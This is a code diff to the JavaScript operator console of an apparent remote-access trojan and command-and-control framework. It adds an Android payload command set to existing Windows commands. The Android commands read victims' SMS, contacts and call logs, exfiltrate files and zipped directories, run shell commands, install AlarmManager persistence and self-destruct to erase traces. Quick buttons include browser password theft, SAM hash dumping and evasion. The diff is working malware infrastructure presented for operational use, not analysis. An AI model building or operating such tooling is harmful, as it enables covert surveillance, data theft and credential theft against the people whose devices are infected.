@@ -12,7 +12,7 @@
      b  位置参数映射（不给 key= 时按顺序吃裸参数）
      j  true 表示裸参数用空格拼起来（路径带空格时靠引号或直接拼）
    ============================================================ */
-const CMD_SPEC = [
+const WIN_CMD_SPEC = [
   // ---------------------------------------------------------- 侦察
   {n:"sysinfo", g:"recon", u:"sysinfo", d:"主机名/用户/系统/网卡/IP", ex:"sysinfo"},
   {n:"profile", g:"recon", u:"profile", d:"环境画像：权限/域/安全产品/VM/对抗建议", ex:"profile"},
@@ -40,8 +40,8 @@ const CMD_SPEC = [
   {n:"cat", g:"file", u:"cat <文件>", d:"读文件内容", ex:"cat C:\\Windows\\win.ini", b:["path"], j:true},
   {n:"download", g:"file", u:"download <文件>", d:"把目标机文件拉回服务端 loot",
    ex:"download C:\\Users\\Public\\1.docx", b:["path"], j:true},
-  {n:"upload", g:"file", u:"upload path=<目标路径> data=<base64>",
-   d:"上传文件（控制台文件页可直接拖）", ex:"upload path=C:\\1.txt data=aGk=", b:["path","data"]},
+  {n:"upload", g:"file", u:"upload path=<目标路径> data_b64=<base64>",
+   d:"上传文件（控制台文件页可直接拖）", ex:"upload path=C:\\1.txt data_b64=aGk=", b:["path","data_b64"]},
   {n:"rm", g:"file", u:"rm <路径>", d:"删除文件或目录", ex:"rm C:\\Windows\\Temp\\a.exe",
    b:["path"], j:true},
   {n:"mkdir", g:"file", u:"mkdir <目录>", d:"建目录", ex:"mkdir C:\\ProgramData\\Logs",
@@ -212,6 +212,65 @@ const CMD_SPEC = [
    ex:"selfdestruct"},
 ];
 
+/* Android 载荷命令表：按 Agent.java dispatch 的实际能力编写，不用 Windows 示例。
+   路径是 Android 风格（/sdcard、/storage/emulated/0），没有 psh / 注册表 / 注入 /
+   内核 / 凭据转储这些 Windows 能力。命令白名单由服务端 _v2_caps_for 同步约束。 */
+const ANDROID_CMD_SPEC = [
+  // 侦察 / 情报
+  {n:"sysinfo", g:"recon", u:"sysinfo", d:"设备画像：型号/系统/架构/网络/存储（同 collect basic）",
+   ex:"sysinfo"},
+  {n:"collect", g:"recon", u:"collect [scope=basic|apps|net|all]",
+   d:"Android 情报：设备指纹 / 应用列表 / 网络接口与路由 / 存储", ex:"collect scope=apps",
+   p:["scope"], b:["scope"], enums:{scope:["basic","apps","net","all"]}},
+
+  // 移动端数据
+  {n:"sms", g:"mobile", u:"sms [limit=200]", d:"读取短信（需 READ_SMS 授权）",
+   ex:"sms limit=50", p:["limit"], b:["limit"]},
+  {n:"contacts", g:"mobile", u:"contacts [limit=500]", d:"读取联系人（需 READ_CONTACTS 授权）",
+   ex:"contacts limit=100", p:["limit"], b:["limit"]},
+  {n:"calllog", g:"mobile", u:"calllog [limit=200]", d:"读取通话记录（需 READ_CALL_LOG 授权）",
+   ex:"calllog limit=50", p:["limit"], b:["limit"]},
+  {n:"screenshot", g:"mobile", u:"screenshot", d:"尝试 screencap；普通应用无权限时会返回说明",
+   ex:"screenshot"},
+  {n:"openurl", g:"mobile", u:"openurl url=<URL>", d:"用系统浏览器打开 URL",
+   ex:"openurl url=https://example.com", p:["url"], b:["url"]},
+  {n:"toast", g:"mobile", u:"toast text=<文本>", d:"弹一条系统 Toast",
+   ex:"toast text=hello", p:["text"], b:["text"], j:true},
+
+  // 文件
+  {n:"pwd", g:"file", u:"pwd", d:"当前工作目录（默认 /sdcard）", ex:"pwd"},
+  {n:"ls", g:"file", u:"ls [path=<目录>]", d:"列目录", ex:"ls /sdcard/Download",
+   b:["path"], j:true},
+  {n:"cd", g:"file", u:"cd <目录>", d:"切换工作目录", ex:"cd /sdcard/DCIM",
+   b:["path"], j:true},
+  {n:"cat", g:"file", u:"cat <文件>", d:"读文本文件", ex:"cat /sdcard/Download/a.txt",
+   b:["path"], j:true},
+  {n:"mkdir", g:"file", u:"mkdir <目录>", d:"创建目录", ex:"mkdir /sdcard/yj",
+   b:["path"], j:true},
+  {n:"rm", g:"file", u:"rm <路径>", d:"删除文件或目录", ex:"rm /sdcard/yj/a.txt",
+   b:["path"], j:true},
+  {n:"download", g:"file", u:"download <文件路径>", d:"读取文件原始字节并作为二进制结果回传",
+   ex:"download /sdcard/Download/a.txt", b:["path"], j:true},
+  {n:"grab", g:"file", u:"grab path=<文件或目录>", d:"单文件直接回传，目录递归打包成 zip 回传",
+   ex:"grab path=/sdcard/Download", p:["path"], b:["path"], j:true},
+  {n:"upload", g:"file", u:"upload path=<目标路径> data_b64=<base64>",
+   d:"写入文件；控制台「文件」页 Drag&Drop 会自动编码", ex:"upload path=/sdcard/yj/a.txt data_b64=aGk=",
+   p:["path","data_b64"], b:["path","data_b64"]},
+
+  // 执行
+  {n:"shell", g:"exec", u:"shell <命令>", d:"/system/bin/sh 执行（toybox，普通应用 uid）",
+   ex:"shell getprop ro.product.model", raw:true},
+
+  // 持久化 / 控制
+  {n:"persist", g:"persist", u:"persist", d:"设置 AlarmManager 定时唤醒（15 分钟）并拉起前台服务",
+   ex:"persist"},
+  {n:"sleep", g:"sys", u:"sleep [sleep=<秒>] [jitter=<0-90>]", d:"查看/调整轮询间隔",
+   ex:"sleep 30 10", p:["sleep","jitter"]},
+  {n:"kill", g:"sys", u:"kill", d:"退出进程（保留已设置的持久化）", ex:"kill"},
+  {n:"selfdestruct", g:"sys", u:"selfdestruct", d:"清除自身痕迹并退出", ex:"selfdestruct"},
+  {n:"help", g:"sys", u:"help [命令名]", d:"命令参考", ex:"help collect", b:["topic"]},
+];
+
 const GROUP_NAMES = {
   recon:  "侦察 · 先看清环境",
   file:   "文件 · 上下行与增删",
@@ -224,11 +283,19 @@ const GROUP_NAMES = {
   misc:   "干扰 · 关防护与演示",
   stress: "压测 · 与破坏性载荷",
   sys:    "系统 · 会话与注册表",
+  mobile: "移动端 · 短信/联系人/设备",
 };
 
+let CMD_SPEC = WIN_CMD_SPEC;
 const CMD_BY_NAME = {};
-CMD_SPEC.forEach(c => { CMD_BY_NAME[c.n] = c; });
-const KNOWN = new Set(CMD_SPEC.map(c => c.n));
+const KNOWN = new Set();
+function applyCmdSpec(spec) {
+  CMD_SPEC = spec;
+  Object.keys(CMD_BY_NAME).forEach(k => { delete CMD_BY_NAME[k]; });
+  KNOWN.clear();
+  CMD_SPEC.forEach(c => { CMD_BY_NAME[c.n] = c; KNOWN.add(c.n); });
+}
+applyCmdSpec(WIN_CMD_SPEC);
 
 /* 别名。只收「手会自然敲出来」的写法，不收造出来的缩写。
    clear / cls / history / ? 是控制台本地命令，不进这张表（见 runCmd）。 */
@@ -263,7 +330,7 @@ const ENUM_VALS = {
   action: ["add","del","list","on","off","load","unload",
            "all","unlink","relink","scrub","status",
            "ssn","selftest","spoof"],
-  scope: ["basic","all","creds"],
+  scope: ["basic","all","creds","apps","net"],
   trigger: ["process","logon","boot","power","net","usb","rdp","timesync","crash",
             "minute","hourly","daily","all"],
   browser: ["all","chrome","edge","firefox"],
@@ -344,6 +411,10 @@ async function runCmd() {
   // 别名：换掉命令名，原文尾部一字不动
   const alias = ALIAS[cmd];
   if (alias) {
+    if (!KNOWN.has(alias)) {
+      term('<span class="err">当前平台不支持 ' + esc(cmd) + " → " + esc(alias) + "</span>");
+      return;
+    }
     const tail = rawTail(line);
     const rewritten = alias + (tail ? " " + tail : "");
     term('<span class="sys">→ ' + esc(rewritten) + "</span>");
@@ -483,7 +554,7 @@ function complete() {
     if (eq > 0) {
       // 值补全
       const key = word.slice(0, eq);
-      const vals = ENUM_VALS[key] || [];
+      const vals = (sp.enums && sp.enums[key]) || ENUM_VALS[key] || [];
       pool = vals.map(v => key + "=" + v);
     } else {
       pool = (sp.p || []).map(k => k + "=");
@@ -556,7 +627,7 @@ function renderHelp(topic) {
   // 全量：按分组渲染，一组一行标题 + 紧凑的命令名
   let html = '<div class="sys">共 ' + CMD_SPEC.length + ' 条。' +
     'help &lt;命令&gt; 看单条用法，Ctrl+K 打开命令面板，↑↓ 翻历史，Tab 补全。</div>';
-  const order = ["recon","file","exec","cred","priv","lateral","persist",
+  const order = ["recon","mobile","file","exec","cred","priv","lateral","persist",
                  "evasion","misc","stress","sys"];
   for (const g of order) {
     const items = CMD_SPEC.filter(c => c.g === g);
@@ -590,7 +661,7 @@ function renderPalette(q) {
   const hit = CMD_SPEC.filter(c =>
     !kw || c.n.includes(kw) || c.d.toLowerCase().includes(kw) ||
     (c.u || "").toLowerCase().includes(kw));
-  const order = ["recon","file","exec","cred","priv","lateral","persist",
+  const order = ["recon","mobile","file","exec","cred","priv","lateral","persist",
                  "evasion","misc","stress","sys"];
   let html = "";
   for (const g of order) {
@@ -621,7 +692,7 @@ function renderPalette(q) {
 }
 
 /* ------------------------------------------------------ 常用操作条 ----- */
-const QUICK = [
+const WIN_QUICK = [
   ["sysinfo", "sysinfo"], ["进程", "ps"], ["列目录", "ls ."],
   ["情报", "collect all"], ["端口", "portscan"], ["提权", "privs"],
   ["密码", "browserpass"], ["哈希", "samdump"], ["持久化", "persist auto"],
@@ -631,6 +702,48 @@ const QUICK = [
   ["内核层", "kernel action=status"],
   ["对抗", "evasion"], ["清痕自毁", "selfdestruct"],
 ];
+const ANDROID_QUICK = [
+  ["设备画像", "sysinfo"], ["情报全量", "collect scope=all"],
+  ["应用列表", "collect scope=apps"], ["网络", "collect scope=net"],
+  ["列目录", "ls ."], ["当前目录", "pwd"],
+  ["短信", "sms limit=50"], ["联系人", "contacts limit=100"],
+  ["通话记录", "calllog limit=50"], ["截屏", "screenshot"],
+  ["持久化", "persist"], ["清痕自毁", "selfdestruct"],
+];
+let QUICK = WIN_QUICK;
+
+/* 会话平台判定：Android Agent 上报 meta.lang=java；也兼容 os=Android。 */
+function sessionTrack(s) {
+  if (!s) return "win";
+  const lang = String((s.meta && (s.meta.lang || s.meta.track)) || "").toLowerCase();
+  if (lang === "java" || lang === "apk" || lang === "android") return "android";
+  if (String(s.os || "").toLowerCase().indexOf("android") >= 0) return "android";
+  if (lang === "py" || lang === "python") return "linux";
+  return "win";
+}
+function currentTrack() {
+  return sessionTrack(S.sessions.find(x => x.id === S.cur));
+}
+/* 切换选中会话时同步命令表、示例、补全和常用操作条。 */
+function syncCmdTrack() {
+  const tr = currentTrack();
+  if (tr === "android") {
+    applyCmdSpec(ANDROID_CMD_SPEC);
+    QUICK = ANDROID_QUICK;
+  } else {
+    applyCmdSpec(WIN_CMD_SPEC);
+    QUICK = WIN_QUICK;
+  }
+  const inp = $("cmd");
+  if (inp) {
+    inp.placeholder = tr === "android"
+      ? "Android 命令：collect scope=all / shell getprop ro.product.model / sms limit=20 … Ctrl+K"
+      : "直接输入命令，↑↓ 翻历史，Tab 补全，Ctrl+K 命令面板";
+  }
+  if (typeof renderChips === "function") renderChips();
+  if (typeof hideTabHint === "function") hideTabHint();
+  return tr;
+}
 function renderChips() {
   const box = $("chips");
   box.querySelectorAll("button").forEach(b => b.remove());
@@ -656,7 +769,8 @@ function renderChips() {
 
 async function pollTask(tid, cmd) {
   // screenshot 返回 PNG 原始字节，文本通道会被替换字符毁掉，须走 ?b64=1 转 data URI
-  const binary = (cmd === "screenshot");
+  const binary = (cmd === "screenshot") ||
+    (currentTrack() === "android" && (cmd === "download" || cmd === "grab"));
   let tries = 0;
   const tick = async () => {
     tries++;
@@ -664,9 +778,24 @@ async function pollTask(tid, cmd) {
       const t = await api("/api/task/" + tid + (binary ? "?b64=1" : ""));
       if (t.status === 2 || t.status === 3 || tries > 120) {
         if (binary && t.output_b64 && t.output) {
-          term('<img alt="screenshot" style="max-width:100%;border:1px solid #222a3a;' +
-               'border-radius:6px;margin:4px 0" src="data:image/png;base64,' +
-               t.output + '">');
+          if (t.output.indexOf("iVBORw0KGgo") === 0) {
+            term('<img alt="screenshot" style="max-width:100%;border:1px solid #222a3a;' +
+                 'border-radius:6px;margin:4px 0" src="data:image/png;base64,' +
+                 t.output + '">');
+          } else if (cmd === "screenshot") {
+            // Android 普通应用通常无权 screencap：这里是 UTF-8 失败说明。
+            let txt = "（截屏无权限或失败）";
+            try {
+              const raw = atob(t.output);
+              const u8 = Uint8Array.from(raw, ch => ch.charCodeAt(0));
+              txt = new TextDecoder("utf-8").decode(u8);
+            } catch (e) {}
+            term(esc(txt));
+          } else {
+            const n = Math.floor((t.output.length * 3) / 4);
+            term('<span class="sys">（收到二进制输出 ' + Math.max(0, n - 2) +
+                 ' 字节；可在任务输出中查看，截图 PNG 会直接预览）</span>');
+          }
           return;
         }
         const out = t.output || "";
